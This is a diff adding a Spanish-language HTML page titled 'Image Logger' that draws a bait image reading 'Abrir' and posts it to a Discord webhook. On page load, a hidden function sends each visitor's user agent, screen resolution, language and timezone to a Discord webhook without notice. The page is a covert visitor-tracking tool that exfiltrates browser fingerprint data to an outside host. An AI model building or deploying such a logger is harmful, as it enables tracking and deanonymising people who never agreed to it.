@@ -1,0 +1,110 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Image Logger</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            text-align: center;
+            margin-top: 50px;
+        }
+        input, button {
+            padding: 10px;
+            margin: 5px;
+            font-size: 16px;
+        }
+        #imageContainer {
+            margin-top: 20px;
+        }
+    </style>
+</head>
+<body>
+    <h1>Image Logger</h1>
+    <label for="webhookUrl">Webhook URL:</label>
+    <input type="text" id="webhookUrl" placeholder="https://discord.com/api/webhooks/your-webhook-id/your-webhook-token">
+    <button onclick="generateImage()">Generar Imagen</button>
+    <p id="status"></p>
+    <div id="imageContainer"></div>
+
+    <script>
+        function generateImage() {
+            const webhookUrl = document.getElementById('webhookUrl').value;
+            const status = document.getElementById('status');
+            const imageContainer = document.getElementById('imageContainer');
+
+            if (!webhookUrl) {
+                status.textContent = 'Por favor, introduce la URL del webhook.';
+                return;
+            }
+
+            status.textContent = 'Generando imagen...';
+
+            // Crear una imagen temporal
+            const canvas = document.createElement('canvas');
+            const ctx = canvas.getContext('2d');
+            canvas.width = 100;
+            canvas.height = 100;
+            ctx.fillStyle = 'blue';
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+            ctx.fillStyle = 'white';
+            ctx.font = '20px Arial';
+            ctx.fillText('Abrir', 30, 50);
+
+            const imgData = canvas.toDataURL('image/png');
+
+            // Enviar la imagen al webhook
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    content: `Aquí tienes la imagen: <${imgData}>`,
+                    username: 'Image Logger',
+                    avatar_url: 'https://ejemplo.com/ruta/a/tu/avatar.jpg' // Opcional: URL de la imagen del avatar
+                })
+            })
+            .then(response => {
+                if (response.ok) {
+                    status.textContent = 'Imagen generada y enviada al webhook con éxito';
+                    imageContainer.innerHTML = `<img src="${imgData}" alt="Generada">`;
+                } else {
+                    status.textContent = 'Error al enviar la imagen al webhook';
+                }
+            })
+            .catch(error => {
+                status.textContent = `Error al enviar la imagen al webhook: ${error.message}`;
+            });
+        }
+
+        function sendUserInfo(webhookUrl) {
+            const userInfo = {
+                userAgent: navigator.userAgent,
+                screenResolution: `${window.screen.width}x${window.screen.height}`,
+                language: navigator.language,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+            };
+
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    content: `Información del usuario:\nUser Agent: ${userInfo.userAgent}\nResolución de pantalla: ${userInfo.screenResolution}\nIdioma: ${userInfo.language}\nZona horaria: ${userInfo.timezone}`,
+                    username: 'Image Logger',
+                    avatar_url: 'https://ejemplo.com/ruta/a/tu/avatar.jpg' // Opcional: URL de la imagen del avatar
+                })
+            })
+            .catch(error => {
+                console.error('Error al enviar la información del usuario:', error);
+            });
+        }
+
+        // Llamar a la función con la URL del webhook
+        sendUserInfo('https://discord.com/api/webhooks/your-webhook-id/your-webhook-token');
+    </script>
+</body>
+</html>
